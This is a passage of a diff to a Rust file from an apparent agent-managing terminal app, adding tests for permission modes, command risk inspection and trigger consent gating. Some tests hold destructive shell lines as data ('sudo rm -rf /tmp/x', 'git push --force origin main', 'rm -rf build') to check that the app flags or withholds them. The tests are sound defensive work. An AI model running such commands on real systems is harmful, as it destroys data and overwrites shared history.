-        CommandError::new(
-            "no_such_path",
-            format!("{} cannot be read: {e}", path.display()),
-        )
-    })?;
-    if !metadata.is_file() {
-        return Err(CommandError::new(
-            "not_an_image",
-            format!("{} is not a file.", path.display()),
-        ));
-    }
-    if metadata.len() > MAX_THEME_IMAGE {
-        return Err(CommandError::new(
-            "not_an_image",
-            format!(
-                "{} is {} bytes, which is larger than the {} MiB Tervin will read \
-                 for a palette. A photograph fits; this is probably not one.",
-                path.display(),
-                metadata.len(),
-                MAX_THEME_IMAGE >> 20
-            ),
-        ));
-    }
-    let bytes = std::fs::read(path).map_err(|e| {
-        CommandError::new(
-            "not_an_image",
-            format!("{} could not be read: {e}", path.display()),
-        )
-    })?;
-    use base64::Engine as _;
-    Ok(ThemeImage {
-        mime: mime.to_string(),
-        base64: base64::engine::general_purpose::STANDARD.encode(bytes),
-    })
-}
-
-/// Read an image the user chose, for palette generation.
-///
-/// The webview cannot read a path itself, which is the point of the boundary — so the
-/// bytes cross it once, whole, and the webview decodes them on a canvas it already
-/// owns. The bound is the extension table and [`MAX_THEME_IMAGE`]: unlike
-/// [`theme_import`] there is no parse on this side to narrow what comes back, because
-/// the only decoder for a JPEG here is the webview's, so the honest statement is that
-/// this returns the file the user picked when its name and size say "image" and
-/// refuses it otherwise.
-#[tauri::command]
-pub async fn theme_image(path: String) -> Result<ThemeImage> {
-    blocking(move || read_theme_image(Path::new(&path))).await
 }
 
 // ======================================================== universal search
@@ -10760,10 +17990,9 @@ fn commit_is_within(commit: &git_service::Commit, filters: &SearchFilters) -> bo
     if filters.since.is_none() && filters.until.is_none() {
         return true;
     }
-    let Ok(at) = chrono::DateTime::parse_from_rfc3339(&commit.date) else {
+    let Ok(at) = Timestamp::parse_rfc3339(&commit.date) else {
         return true;
     };
-    let at = at.with_timezone(&chrono::Utc);
     filters.since.is_none_or(|since| at >= since) && filters.until.is_none_or(|until| at <= until)
 }
 
@@ -10785,7 +18014,291 @@ pub async fn search_all(
 #[cfg(test)]
 mod tests {
     use super::*;
+
+    /// The window types both events as a `BlockSummary` and nothing compares the two. A whole
+    /// `Block` has its size at `output.total_bytes`, so every listener that read `output_total`
+    /// got nothing, and no finished card was ever drawn from the store.
+    #[test]
+    fn a_block_event_carries_the_summary_the_window_reads() {
+        let mut emits = 0;
+        for source in [include_str!("commands.rs"), include_str!("agent_blocks.rs")] {
+            let host = source.split("\n#[cfg(test)]\nmod ").next().unwrap();
+            for name in ["started", "finished"] {
+                for call in host.split(&format!("emit(\"block://{name}\", ")).skip(1) {
+                    emits += 1;
+                    assert!(
+                        call.starts_with("BlockSummary::from("),
+                        "{:?}",
+                        call.lines().next()
+                    );
+                }
+            }
+        }
+        assert_eq!(emits, 5, "an emit this test does not know how to read");
+    }
+
+    #[test]
+    fn a_page_crosses_ipc_as_raw_bytes() {
+        use tauri::ipc::IpcResponse;
+        let page = block_engine::OutputPage {
+            start: 258,
+            lines_above: 7,
+            prefix: b"\x1b[0;31m".to_vec(),
+            // Not UTF-8, which a string on the way would have replaced.
+            bytes: vec![b'a', 0xff, b'\n'],
+            pane_only: false,
+        };
+        let InvokeResponseBody::Raw(wire) = page_response(page).body().unwrap() else {
+            panic!("a page of terminal bytes went out as JSON");
+        };
+        assert_eq!(wire[..8], 258u64.to_le_bytes());
+        assert_eq!(wire[8..16], 7u64.to_le_bytes());
+        assert_eq!(wire[16..24], 0u64.to_le_bytes());
+        assert_eq!(&wire[24..], b"\x1b[0;31ma\xff\n");
+    }
+
+    #[test]
+    fn only_a_browser_act_or_read_request_is_held_to_its_approval_row() {
+        use rules_engine::ActionKind;
+        assert!(browse_approval(
+            "browser-act click at http://localhost:5173",
+            ActionKind::ToolCall
+        ));
+        // An attach is not handed over on an approval the audit does not hold (034 FR-008).
+        assert!(browse_approval(
+            "browser-read screenshot at http://localhost:5173",
+            ActionKind::ToolCall
+        ));
+        assert!(!browse_approval("browser-read --help", ActionKind::Command));
+        // A shell line that happens to start with the verb's name is a shell line (#587).
+        assert!(!browse_approval("browser-act --help", ActionKind::Command));
+        assert!(!browse_approval("ls", ActionKind::ToolCall));
+    }
+
+    /// A Codex app-server session as it resumes under a hold: read-only, and refusing wider.
+    struct HeldCodex(&'static str);
+
+    #[tokio::test]
+    async fn a_codex_thread_launched_on_exec_is_continued_on_exec() {
+        // `exec` reports its sandbox as its mode and refuses a change of it, so asking for the
+        // recorded `exec` again stopped every such session.
+        let mut thread = launched_thread(
+            tervin_core::AgentIdentity::new("codex", "Codex", tervin_core::Tier::Structured),
+            ThreadId::new(),
+            "/w".into(),
+            "t".into(),
+            None,
+        );
+        thread.launch = serde_json::from_value(serde_json::json!({
+            "profile_id": "codex", "permission_mode": agent_runtime::codex::runtime::EXEC_MODE,
+        }))
+        .unwrap();
+        assert_eq!(
+            resumed_as_launched(&thread, &HeldCodex("codex sandbox")).await,
+            Ok(None)
+        );
+        // A Thread that ran on the app-server is still not continued on `exec`.
+        thread.launch.as_mut().unwrap().permission_mode = Some("workspace-write".into());
+        assert!(resumed_as_launched(&thread, &HeldCodex("codex sandbox"))
+            .await
+            .is_err());
+    }
+
+    #[async_trait::async_trait]
+    impl agent_runtime::AgentSession for HeldCodex {
+        async fn send_input(
+            &self,
+            _: String,
+            _: Vec<agent_runtime::Attachment>,
+        ) -> std::result::Result<agent_runtime::runtime::Sent, agent_runtime::RuntimeError>
+        {
+            Err(agent_runtime::RuntimeError::SessionEnded)
+        }
+        async fn interrupt(&self) -> std::result::Result<(), agent_runtime::RuntimeError> {
+            Ok(())
+        }
+        async fn set_permission_mode(
+            &self,
+            mode: &str,
+        ) -> std::result::Result<(), agent_runtime::RuntimeError> {
+            if mode == "read-only" {
+                return Ok(());
+            }
+            Err(agent_runtime::RuntimeError::Unsupported {
+                runtime: "codex".into(),
+                feature: format!("{mode}: a wider sandbox on this Thread"),
+            })
+        }
+        fn session_metadata(&self) -> agent_runtime::SessionMetadata {
+            agent_runtime::SessionMetadata {
+                permission_mode: Some(self.0.into()),
+                ..Default::default()
+            }
+        }
+        fn permissions(&self) -> agent_runtime::runtime::PermissionState {
+            agent_runtime::runtime::PermissionState {
+                mode: "read-only".into(),
+                tervin_can_intercept: true,
+                explanation: String::new(),
+                denials: Vec::new(),
+            }
+        }
+        fn diagnostics(&self) -> Vec<agent_runtime::runtime::RuntimeDiagnostic> {
+            Vec::new()
+        }
+        fn capabilities(&self) -> tervin_core::Capabilities {
+            tervin_core::Capabilities::unknown(tervin_core::Tier::Structured)
+        }
+        fn is_running(&self) -> bool {
+            true
+        }
+        async fn shutdown(&self) -> std::result::Result<(), agent_runtime::RuntimeError> {
+            Ok(())
+        }
+    }
+
+    #[tokio::test]
+    async fn a_codex_sandbox_a_person_chose_is_recorded_before_the_turn_that_puts_it_in_force() {
+        // Codex reports the sandbox in force until its next turn starts. Recording that one left
+        // a Thread put in `read-only` to be resumed in `workspace-write`.
+        let store = Arc::new(block_engine::Store::open_in_memory().unwrap());
+        let mut thread = launched_thread(
+            tervin_core::AgentIdentity::new("codex", "Codex", tervin_core::Tier::Structured),
+            ThreadId::new(),
+            "/w".into(),
+            "t".into(),
+            None,
+        );
+        thread.launch = serde_json::from_value(serde_json::json!({ "profile_id": "codex" })).ok();
+        store.upsert_thread(&thread).unwrap();
+        set_thread_mode(
+            store.clone(),
+            Arc::new(HeldCodex("workspace-write")),
+            thread.id.clone(),
+            "read-only".into(),
+        )
+        .await
+        .unwrap();
+        let launch = store.get_thread(&thread.id).unwrap().unwrap().launch;
+        assert_eq!(
+            launch.unwrap().permission_mode.as_deref(),
+            Some("read-only")
+        );
+    }
+
+    #[tokio::test]
+    async fn an_agent_that_moves_on_from_the_mode_it_accepted_is_not_gone_on_with() {
+        // The session accepts `read-only` and reports `edit` once it is read again.
+        let mut thread = launched_thread(
+            tervin_core::AgentIdentity::new("an-acp", "Agent", tervin_core::Tier::Structured),
+            ThreadId::new(),
+            "/w".into(),
+            "t".into(),
+            None,
+        );
+        thread.launch = serde_json::from_value(serde_json::json!({
+            "profile_id": "an-acp", "reported_mode": { "id": "read-only" },
+        }))
+        .ok();
+        let why = resumed_as_launched(&thread, &HeldCodex("edit"))
+            .await
+            .unwrap_err();
+        assert!(
+            why.contains("`edit`") && why.contains("`read-only`"),
+            "{why}"
+        );
+    }
+
+    #[tokio::test]
+    async fn a_codex_thread_held_read_only_resumes_read_only_though_it_asked_for_workspace_write() {
+        // Build review P2: launched under a Role with neither edit nor shell, the record keeps
+        // the profile's `workspace-write`; restoring it on resume was refused by the hold and
+        // the resumed session stopped. The hold is what it ran in, so nothing is restored.
+        let held = |tools: &[tervin_core::ToolKind], level| {
+            let mut thread = launched_thread(
+                tervin_core::AgentIdentity::new("codex", "Codex", tervin_core::Tier::Structured),
+                ThreadId::new(),
+                "/w".into(),
+                "t".into(),
+                Some(tervin_core::ThreadRole {
+                    id: tervin_core::RoleId::new(),
+                    name: "Reviewer".into(),
+                    glyph: None,
+                    colour: "#000000".into(),
+                    permission: level,
+                    tools: Some(tools.iter().copied().collect()),
+                }),
+            );
+            thread.launch = Some(tervin_core::thread::LaunchRecord {
+                profile_id: "codex".into(),
+                identity: String::new(),
+                model: None,
+                effort: None,
+                permission_mode: Some("workspace-write".into()),
+                reported_mode: None,
+                project: None,
+                repo: None,
+                commit: None,
+                tier: Default::default(),
+                task_id: None,
+                port: None,
+                continues: None,
+            });
+            thread
+        };
+        use tervin_core::{PermissionLevel, ToolKind::*};
+        for thread in [
+            held(&[Read], PermissionLevel::AsRules),
+            held(&tervin_core::ToolKind::ALL, PermissionLevel::Plan),
+        ] {
+            assert_eq!(
+                resumed_as_launched(&thread, &HeldCodex("read-only")).await,
+                Ok(None)
+            );
+        }
+        // A Thread that could write is still put back in the mode it ran in.
+        let open = held(&[Read, Shell], PermissionLevel::AsRules);
+        assert!(resumed_as_launched(&open, &HeldCodex("read-only"))
+            .await
+            .is_err());
+    }
     use std::cell::RefCell;
+
+    #[test]
+    fn the_skills_view_carries_no_file_body() {
+        // Spec 038, part B: names, sizes, the frontmatter and a digest cross to the window; no
+        // `SKILL.md` body, script or reference does.
+        let home = tempfile::tempdir().unwrap();
+        let project = tempfile::tempdir().unwrap();
+        let folder = home.path().join(".claude/skills/pdf");
+        std::fs::create_dir_all(folder.join("scripts")).unwrap();
+        std::fs::write(
+            folder.join("SKILL.md"),
+            "---\nname: pdf\ndescription: Reads PDFs.\n---\nBODY-MARKER-7f3a\n",
+        )
+        .unwrap();
+        std::fs::write(folder.join("scripts/run.sh"), "echo SCRIPT-MARKER-91c2\n").unwrap();
+        let view = skills_view(project.path(), home.path());
+        assert_eq!(view.discovered.skills.len(), 1, "{:?}", view.discovered);
+        let wire = serde_json::to_string(&view).unwrap();
+        assert!(wire.contains("Reads PDFs."), "{wire}");
+        assert!(wire.contains("scripts/run.sh"), "{wire}");
+        assert!(!wire.contains("BODY-MARKER-7f3a"), "{wire}");
+        assert!(!wire.contains("SCRIPT-MARKER-91c2"), "{wire}");
+        assert_eq!(view.project_key, crate::work::project_key(project.path()));
+    }
+
+    #[test]
+    fn every_answer_that_takes_a_request_is_told_to_the_other_windows() {
+        // #501: an approval the agent did not hear took the request too, and a window still
+        // showing it would offer an answer that finds nothing.
+        for taken in ["approved", "denied", "re_evaluate", UNDELIVERED] {
+            assert!(told_to_other_windows(taken), "{taken}");
+        }
+        for pending in ["unknown", UNCONFIRMED, ONCE_ONLY] {
+            assert!(!told_to_other_windows(pending), "{pending}");
+        }
+    }
 
     /// No Thread has a worktree registered, which is what these tests are about: the
     /// project root is the only boundary here, and the widening is proved against
@@ -10814,6 +18327,82 @@ mod tests {
         std::fs::create_dir_all(path.parent().unwrap()).unwrap();
         std::fs::write(path, "").unwrap();
         path.to_path_buf()
+    }
+
+    #[test]
+    fn a_restore_is_told_the_agents_tervin_ships_and_those_a_profile_names() {
+        let dir = tempfile::tempdir().unwrap();
+        let file = dir.path().join("agents.toml");
+        let mut own = AgentProfile::default_claude();
+        own.binary = "/opt/tools/Review Assistant".into();
+        let has = |names: &[String], name: &str| names.iter().any(|n| n == name);
+
+        let loaded = agent_programs_for_restore(&[own.clone()], &file);
+        for name in ["claude", "codex", "gemini", "Review Assistant"] {
+            assert!(has(&loaded, name), "{name}: {loaded:?}");
+        }
+
+        // A file put right since it was loaded names its own agents, not only the loaded ones.
+        let written = toml::to_string(&ProfileConfig {
+            profiles: vec![own],
+            ..Default::default()
+        });
+        std::fs::write(&file, written.unwrap()).unwrap();
+        let on_disk = agent_programs_for_restore(&[], &file);
+        assert!(has(&on_disk, "Review Assistant"), "{on_disk:?}");
+
+        // One that cannot be read is no answer (#484), and so is a link to nowhere: an agent
+        // only it names could not be told from another program. No file at all is an answer.
+        std::fs::write(&file, "[[profile]\nid = ").unwrap();
+        assert!(agent_programs_for_restore(&[], &file).is_empty());
+        std::fs::remove_file(&file).unwrap();
+        std::os::unix::fs::symlink(dir.path().join("away"), &file).unwrap();
+        assert!(agent_programs_for_restore(&[], &file).is_empty());
+        std::fs::remove_file(&file).unwrap();
+        assert!(has(&agent_programs_for_restore(&[], &file), "claude"));
+    }
+
+    #[test]
+    fn the_routing_answer_counts_what_is_loaded_and_carries_the_files_refusal() {
+        let dir = tempfile::tempdir().unwrap();
+        let file = dir.path().join("agents.toml");
+        // A first launch: nothing written, nothing wrong.
+        let first = routing_in_use(&ProfileConfig::default(), &file);
+        assert_eq!((first.rules, first.problem), (0, None));
+        // One that cannot be looked for is not one that was never written.
+        std::fs::write(dir.path().join("plain"), "").unwrap();
+        let unseen = dir.path().join("plain/agents.toml");
+        assert!(routing_in_use(&ProfileConfig::default(), &unseen)
+            .problem
+            .is_some());
+
+        let two = "[[profile]]\nid = \"claude\"\nname = \"Claude\"\nruntime_id = \"claude-code\"\n\
+                   binary = \"claude\"\n[[routing.rule]]\nid = \"a\"\nagent = \"codex\"\n\
+                   [[routing.rule]]\nid = \"b\"\nagent = \"codex\"\nenabled = false\n";
+        std::fs::write(&file, two).unwrap();
+        let loaded = ProfileConfig::read(&file).unwrap();
+        let mut said = RoutingInUse {
+            rules: 2,
+            off: 1,
+            default_runtime: Some("claude-code".into()),
+            problem: None,
+        };
+        assert_eq!(routing_in_use(&loaded, &file), said);
+
+        // The watcher keeps the two loaded; the same answer says the file is not them.
+        std::fs::write(&file, format!("{two}[[routing.rule]\n")).unwrap();
+        said.problem = ProfileConfig::read(&file).err();
+        assert!(said
+            .problem
+            .as_ref()
+            .unwrap()
+            .contains("could not be parsed"));
+        assert_eq!(routing_in_use(&loaded, &file), said);
+
+        std::fs::remove_file(&file).unwrap();
+        let gone = routing_in_use(&loaded, &file);
+        assert_eq!(gone.rules, 2);
+        assert!(gone.problem.unwrap().contains("could not be read"));
     }
 
     #[test]
@@ -10892,24 +18481,6 @@ mod tests {
         );
     }
 
-    #[test]
-    fn an_index_that_has_not_walked_anything_is_not_reported_as_a_project() {
-        // The state `onboarding_survey` reads on a first launch that reached step 2
-        // before the startup walk finished. `Some` here draws a "Project" heading over
-        // an empty line and says `truncated: false` about a tree nothing looked at.
-        assert_eq!(walked_root(&file_index::Snapshot::default()), None);
-
-        let walked = file_index::Snapshot {
-            root: PathBuf::from("/tmp/tervin-walked"),
-            ..Default::default()
-        };
-        assert_eq!(
-            walked_root(&walked),
-            Some(Path::new("/tmp/tervin-walked")),
-            "a walk that finished has a root and must still be reported"
-        );
-    }
-
     /// What `command_inspect` sends the completion menu's strip.
     ///
     /// Grouped so `cargo test -p tervin-app -- inspector` runs them together. The claims
@@ -10950,7 +18521,7 @@ mod tests {
                 "ls -la",
                 "git push --force origin main",
             ] {
-                let seen = inspect_line(line, INSPECT_CWD, &no_aliases());
+                let seen = inspect_line(line, INSPECT_CWD, &no_aliases(), None);
                 assert!(
                     !seen.parse.line.enforceable,
                     "{line}: the line came back as if Tervin held a gate on it"
@@ -10972,7 +18543,12 @@ mod tests {
 
         #[test]
         fn a_compound_line_arrives_as_two_commands_with_a_tier_each() {
-            let seen = inspect_line("sudo rm -rf /tmp/x && git push", INSPECT_CWD, &no_aliases());
+            let seen = inspect_line(
+                "sudo rm -rf /tmp/x && git push",
+                INSPECT_CWD,
+                &no_aliases(),
+                None,
+            );
 
             let names: Vec<&str> = seen
                 .parse
@@ -10985,9 +18561,11 @@ mod tests {
                 seen.parse.commands[0].risk.level,
                 tervin_core::RiskLevel::Critical
             );
+            // Spec 054 asks before every push, because no reading of a push's line settles
+            // which refs it changes on the remote (D38): High, and below the `sudo` row.
             assert_eq!(
                 seen.parse.commands[1].risk.level,
-                tervin_core::RiskLevel::Low
+                tervin_core::RiskLevel::High
             );
             // Nothing was aliased, so the strip shows the line as it was typed.
             assert!(seen.expansion.is_none());
@@ -11007,7 +18585,7 @@ mod tests {
                 "deploy='kubectl apply -f k8s/ --context prod-cluster'\n",
             );
 
-            let seen = inspect_line("deploy", INSPECT_CWD, &aliases);
+            let seen = inspect_line("deploy", INSPECT_CWD, &aliases, None);
 
             assert_eq!(seen.parse.commands.len(), 1);
             assert_eq!(seen.parse.commands[0].program, "kubectl");
@@ -11038,7 +18616,7 @@ mod tests {
                 "the fixture is not a function"
             );
 
-            let seen = inspect_line("deploy", INSPECT_CWD, &aliases);
+            let seen = inspect_line("deploy", INSPECT_CWD, &aliases, None);
 
             assert_eq!(seen.parse.commands.len(), 1);
             // Not `low`. The floor is the one `classify` already uses for a command it
@@ -11064,7 +18642,7 @@ mod tests {
             // And the same name on a machine where it is not a function is untouched:
             // this adds a fact about the user's shell, not a blanket downgrade.
             assert_eq!(
-                inspect_line("deploy", INSPECT_CWD, &no_aliases())
+                inspect_line("deploy", INSPECT_CWD, &no_aliases(), None)
                     .parse
                     .line
                     .level,
@@ -11080,7 +18658,7 @@ mod tests {
             // disk" — describes a program whose body Tervin cannot read, which is the one
             // place a Guided line could be confidently wrong. `inspect_line` re-reads the
             // parse after folding the unknown in, and this is what that re-read buys.
-            let plain = inspect_line("cd crates", INSPECT_CWD, &no_aliases());
+            let plain = inspect_line("cd crates", INSPECT_CWD, &no_aliases(), None);
             assert!(
                 plain
                     .parse
@@ -11093,7 +18671,7 @@ mod tests {
 
             let mut aliases = no_aliases();
             aliases.absorb(shell_integration::Shell::Zsh, "\u{1}fn\u{1}cd\n");
-            let shadowed = inspect_line("cd crates", INSPECT_CWD, &aliases);
+            let shadowed = inspect_line("cd crates", INSPECT_CWD, &aliases, None);
 
             assert_eq!(shadowed.parse.explanation, None);
             // And the row still says why, rather than going quiet in both places at once.
@@ -11112,7 +18690,7 @@ mod tests {
             let mut aliases = no_aliases();
             aliases.absorb(shell_integration::Shell::Zsh, "\u{1}fn\u{1}git\n");
 
-            let seen = inspect_line("git push --force origin main", INSPECT_CWD, &aliases);
+            let seen = inspect_line("git push --force origin main", INSPECT_CWD, &aliases, None);
 
             assert_eq!(
                 seen.parse.commands[0].risk.level,
@@ -11138,7 +18716,7 @@ mod tests {
                 ..Default::default()
             };
 
-            let seen = inspect_line("deploy", INSPECT_CWD, &unread);
+            let seen = inspect_line("deploy", INSPECT_CWD, &unread, None);
 
             assert!(
                 seen.caveats
@@ -11157,7 +18735,7 @@ mod tests {
                 enumerated: true,
                 ..Default::default()
             };
-            assert!(inspect_line("deploy", INSPECT_CWD, &answered)
+            assert!(inspect_line("deploy", INSPECT_CWD, &answered, None)
                 .caveats
                 .is_empty());
         }
@@ -11182,7 +18760,7 @@ mod tests {
                 "the fixture is not a global alias"
             );
 
-            let seen = inspect_line("kubectl apply -f k8s/ PROD", INSPECT_CWD, &aliases);
+            let seen = inspect_line("kubectl apply -f k8s/ PROD", INSPECT_CWD, &aliases, None);
 
             let caveat = seen
                 .caveats
@@ -11195,9 +18773,59 @@ mod tests {
             assert!(caveat.contains("global alias"), "{caveat}");
 
             // A line that does not use it says nothing about it.
-            assert!(inspect_line("kubectl get pods", INSPECT_CWD, &aliases)
-                .caveats
-                .is_empty());
+            assert!(
+                inspect_line("kubectl get pods", INSPECT_CWD, &aliases, None)
+                    .caveats
+                    .is_empty()
+            );
+        }
+
+        #[test]
+        fn the_strip_never_reads_a_repository_in_054() {
+            // Spec 054, FR-028 (T027): the strip has the pane's directory but no record of
+            // its environment, so `command_inspect` passes no execution evidence and the
+            // rules engine reads no repository. `git checkout topic`, where `topic` is a
+            // local branch with no file of its name, still asks there.
+            let source = include_str!("commands.rs");
+            let body = source
+                .split("pub fn command_inspect(")
+                .nth(1)
+                .and_then(|rest| rest.split("\npub fn ").next())
+                .expect("command_inspect is in this file");
+            assert!(
+                body.contains("inspect_line(&line, &cwd, &crate::aliases_snapshot(), None)"),
+                "command_inspect passes execution evidence"
+            );
+            let git = std::path::Path::new("/usr/bin/git");
+            if !git.exists() {
+                eprintln!("skipped the repository half: {} is absent", git.display());
+                return;
+            }
+            let repo =
+                std::env::temp_dir().join(format!("tervin-054-strip-{}", std::process::id()));
+            let _ = std::fs::remove_dir_all(&repo);
+            std::fs::create_dir_all(&repo).expect("a scratch repository");
+            let run = |args: &[&str]| {
+                let out = std::process::Command::new(git)
+                    .args(args)
+                    .current_dir(&repo)
+                    .env("GIT_CONFIG_GLOBAL", "/dev/null")
+                    .env("GIT_CONFIG_NOSYSTEM", "1")
+                    .env("GIT_AUTHOR_NAME", "Tervin")
+                    .env("GIT_AUTHOR_EMAIL", "tervin@example.invalid")
+                    .env("GIT_COMMITTER_NAME", "Tervin")
+                    .env("GIT_COMMITTER_EMAIL", "tervin@example.invalid")
+                    .output()
+                    .expect("git runs");
+                assert!(out.status.success(), "git {args:?}");
+            };
+            run(&["init", "-q", "-b", "main"]);
+            run(&["commit", "-q", "--allow-empty", "-m", "one"]);
+            run(&["branch", "topic"]);
+            let dir = repo.to_str().expect("a UTF-8 scratch path");
+            let seen = inspect_line("git checkout topic", dir, &no_aliases(), None);
+            assert!(seen.parse.line.level >= tervin_core::RiskLevel::High);
+            let _ = std::fs::remove_dir_all(&repo);
         }
 
         #[test]
@@ -11209,6 +18837,7 @@ mod tests {
                 "sudo rm -rf /tmp/x && git push",
                 INSPECT_CWD,
                 &no_aliases(),
+                None,
             ))
             .expect("the inspection has to serialise to reach the UI at all");
 
@@ -11270,7 +18899,7 @@ mod tests {
     /// field that decides whether a command is run at all.
     mod fired_payload {
         use super::*;
-        use crate::state::Consent;
+        use crate::state::TriggerConsent;
         use block_engine::trigger::{CompiledTriggers, Trigger, TriggerAction, TriggerSource};
 
         fn compile(triggers: &[Trigger]) -> CompiledTriggers {
@@ -11303,8 +18932,8 @@ mod tests {
         }
 
         /// An answer that stands, for a test that is not about the timestamp.
-        fn given() -> Consent {
-            Consent::Given {
+        fn given() -> TriggerConsent {
+            TriggerConsent::Given {
                 at: "2026-08-15T09:00:00Z".to_string(),
             }
         }
@@ -11322,13 +18951,14 @@ mod tests {
 
             let payload = trigger_fired_payload(
                 &compiled,
-                Consent::Unasked,
+                TriggerConsent::Unasked,
                 &PaneId::from_external("pane-1".to_string()),
                 Some(&block),
-                &trigger.id,
-                &trigger.name,
+                &trigger,
+                None,
                 Some(12),
                 "error[E0308]: mismatched types",
+                || 7,
             );
 
             // Every key `api.TriggerFired` declares. A rename on this side compiles and
@@ -11355,13 +18985,14 @@ mod tests {
                 Trigger::new("Quiet", "^error:").with_actions(vec![TriggerAction::Capture]);
             let payload = trigger_fired_payload(
                 &compile(std::slice::from_ref(&trigger)),
-                Consent::Unasked,
+                TriggerConsent::Unasked,
                 &PaneId::from_external("pane-1".to_string()),
                 None,
-                &trigger.id,
-                &trigger.name,
+                &trigger,
+                None,
                 None,
                 "error: quietly",
+                || 7,
             );
 
             assert_eq!(payload["notify"], false);
@@ -11391,13 +19022,14 @@ mod tests {
 
             let payload = trigger_fired_payload(
                 &compiled,
-                Consent::Unasked,
+                TriggerConsent::Unasked,
                 &PaneId::from_external("pane-1".to_string()),
                 Some(&block),
-                &trigger.id,
-                &trigger.name,
+                &trigger,
+                None,
                 Some(12),
                 "error[E0308]: mismatched types",
+                || 7,
             );
 
             // Both of them, in the order they were written: the one that did not ask is
@@ -11431,13 +19063,14 @@ mod tests {
                 }]);
             let payload = trigger_fired_payload(
                 &compile(&[Trigger::new("Something else", "warning:")]),
-                Consent::Unasked,
+                TriggerConsent::Unasked,
                 &PaneId::from_external("pane-1".to_string()),
                 None,
-                &deleted.id,
-                &deleted.name,
+                &deleted,
+                None,
                 None,
                 "error: gone",
+                || 7,
             );
 
             assert_eq!(payload["run"], serde_json::json!([]));
@@ -11458,13 +19091,14 @@ mod tests {
                 Trigger::new("Warning", "warning:").with_actions(vec![TriggerAction::Notify]);
             let payload = trigger_fired_payload(
                 &compile(std::slice::from_ref(&trigger)),
-                Consent::Unasked,
+                TriggerConsent::Unasked,
                 &PaneId::from_external("pane-1".to_string()),
                 None,
-                &trigger.id,
-                &trigger.name,
+                &trigger,
+                None,
                 None,
                 "warning: unused",
+                || 7,
             );
             assert_eq!(payload["run"], serde_json::json!([]));
             // Null rather than absent, and null because nothing was held back: the
@@ -11481,16 +19115,17 @@ mod tests {
         mod from_a_cloned_repository {
             use super::*;
 
-            fn fire(trigger: &Trigger, consent: Consent) -> serde_json::Value {
+            fn fire(trigger: &Trigger, consent: TriggerConsent) -> serde_json::Value {
                 trigger_fired_payload(
                     &compile(std::slice::from_ref(trigger)),
                     consent,
                     &PaneId::from_external("pane-1".to_string()),
                     Some(&BlockId::new()),
-                    &trigger.id,
-                    &trigger.name,
+                    trigger,
+                    None,
                     Some(3),
                     "error[E0308]: mismatched types",
+                    || 7,
                 )
             }
 
@@ -11501,7 +19136,7 @@ mod tests {
                     r"^error\[E\d+\]",
                     "notify = true\nrun = \"cargo check\"\n",
                 );
-                let payload = fire(&trigger, Consent::Unasked);
+                let payload = fire(&trigger, TriggerConsent::Unasked);
 
                 // Nothing for the renderer to put to `rules_evaluate`: it reads `run`
                 // and there is nothing in it. That is the gate — a flag it had to
@@ -11509,7 +19144,7 @@ mod tests {
                 assert_eq!(payload["run"], serde_json::json!([]));
                 assert_eq!(
                     payload["withheld"],
-                    serde_json::json!({ "reason": "unasked", "run": 1, "startThread": 0 })
+                    serde_json::json!({ "reason": "unasked", "run": 1, "startThread": 0, "keepsPane": false })
                 );
                 // And the match itself still happened and is still said. Withholding the
                 // command is not withholding the fact that output matched, which is the
@@ -11538,14 +19173,19 @@ mod tests {
                 // once and is watching a trigger they enabled stop working.
                 let trigger =
                     from_the_project("Rust error", r"^error\[E\d+\]", "run = \"cargo check\"\n");
-                let payload = fire(
-                    &trigger,
-                    Consent::Stale {
-                        at: "2026-08-01T09:00:00Z".to_string(),
-                    },
-                );
-                assert_eq!(payload["run"], serde_json::json!([]));
-                assert_eq!(payload["withheld"]["reason"], "stale");
+                for was_approved in [true, false] {
+                    let payload = fire(
+                        &trigger,
+                        TriggerConsent::Stale {
+                            at: "2026-08-01T09:00:00Z".to_string(),
+                            was_approved,
+                        },
+                    );
+                    assert_eq!(payload["run"], serde_json::json!([]));
+                    assert_eq!(payload["withheld"]["reason"], "stale");
+                    // The pane is held only for a command somebody approved once.
+                    assert_eq!(payload["withheld"]["keepsPane"], was_approved);
+                }
             }
 
             #[test]
@@ -11558,11 +19198,11 @@ mod tests {
                     "FAILED",
                     "start_thread = { prompt = \"Find out why.\", attach_output = true }\n",
                 );
-                let payload = fire(&trigger, Consent::Unasked);
+                let payload = fire(&trigger, TriggerConsent::Unasked);
                 assert_eq!(payload["startThread"], serde_json::json!([]));
                 assert_eq!(
                     payload["withheld"],
-                    serde_json::json!({ "reason": "unasked", "run": 0, "startThread": 1 })
+                    serde_json::json!({ "reason": "unasked", "run": 0, "startThread": 1, "keepsPane": false })
                 );
             }
 
@@ -11576,7 +19216,7 @@ mod tests {
                     "deprecated",
                     "highlight = true\nnotify = true\ncapture = true\n",
                 );
-                let payload = fire(&trigger, Consent::Unasked);
+                let payload = fire(&trigger, TriggerConsent::Unasked);
                 assert!(payload["withheld"].is_null());
                 assert_eq!(payload["run"], serde_json::json!([]));
                 assert_eq!(payload["triggerName"], "Deprecation");
@@ -11595,8 +19235,58 @@ mod tests {
                 // a committed file will do. The listing has no row for an action the file
                 // did not ask for, so the disclosure and the behaviour now agree.
                 let trigger = from_the_project("Deprecation", "deprecated", "capture = true\n");
-                let payload = fire(&trigger, Consent::Unasked);
+                let payload = fire(&trigger, TriggerConsent::Unasked);
                 assert_eq!(payload["notify"], false);
+            }
+
+            #[test]
+            fn a_match_runs_its_own_triggers_command_and_not_the_one_now_at_its_id() {
+                // #471: the set was reloaded for another project between the match and
+                // this, and that project's first trigger has the same id.
+                let matched = from_the_project("Build", "error", "run = \"cargo check\"\n");
+                let now = from_the_project("Build", "error", "run = \"rm -rf build\"\n");
+                assert_eq!(matched.id, now.id);
+                let payload = trigger_fired_payload(
+                    &compile(std::slice::from_ref(&now)),
+                    given(),
+                    &PaneId::from_external("pane-1".to_string()),
+                    None,
+                    &matched,
+                    None,
+                    None,
+                    "error: no",
+                    || 7,
+                );
+                assert_eq!(payload["run"], serde_json::json!(["cargo check"]));
+                assert_eq!(payload["match"], 7);
+            }
+
+            #[test]
+            fn a_trigger_from_settings_changed_since_the_match_asks_for_nothing() {
+                // #471, for the user's own: an edit between the match and this.
+                let matched =
+                    Trigger::new("Build", "^error").with_actions(vec![TriggerAction::Run {
+                        command: "cargo check".to_string(),
+                    }]);
+                let now = Trigger {
+                    actions: vec![TriggerAction::Run {
+                        command: "rm -rf build".to_string(),
+                    }],
+                    ..matched.clone()
+                };
+                let payload = trigger_fired_payload(
+                    &compile(std::slice::from_ref(&now)),
+                    TriggerConsent::Unasked,
+                    &PaneId::from_external("pane-1".to_string()),
+                    None,
+                    &matched,
+                    None,
+                    None,
+                    "error: no",
